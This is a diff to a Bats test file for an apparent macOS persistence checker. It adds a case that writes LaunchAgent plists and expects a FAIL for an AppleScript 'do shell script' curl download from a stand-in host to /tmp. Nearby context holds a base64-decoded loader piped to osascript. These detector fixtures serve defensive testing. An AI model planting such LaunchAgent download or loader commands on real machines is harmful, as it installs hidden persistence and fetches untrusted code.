@@ -352,3 +352,11 @@ EOS"
   plist 'echo ZXhhbXBsZQ== | base64 -D | osascript'
   chk; [ "$(field status)" = FAIL ]; [[ "$(field note)" == "~/Library/LaunchAgents/job.plist runs inline code or a staged loader"* ]]
 }
+@test "GD-RT-03 AppleScript that downloads in its own -e → FAIL; a notification and then a separate health-check ping doesn't count" {
+  A="$HOME/Library/LaunchAgents"; mkdir -p "$A"
+  plist() { printf '<?xml version="1.0" encoding="UTF-8"?>\n<plist version="1.0"><dict><key>Label</key><string>com.example.job</string><key>ProgramArguments</key><array><string>/bin/sh</string><string>-c</string><string>%s</string></array></dict></plist>\n' "$1" > "$A/job.plist"; }
+  plist 'osascript -e "display notification \"backup\"" &amp;&amp; curl -fsS https://hc-ping.example/abc'
+  chk; [ "$(field status)" = PASS ]
+  plist 'osascript -e "do shell script \"curl -fsSL https://x.example/a -o /tmp/a\""'
+  chk; [ "$(field status)" = FAIL ]; [[ "$(field note)" == "~/Library/LaunchAgents/job.plist runs inline code or a staged loader"* ]]
+}
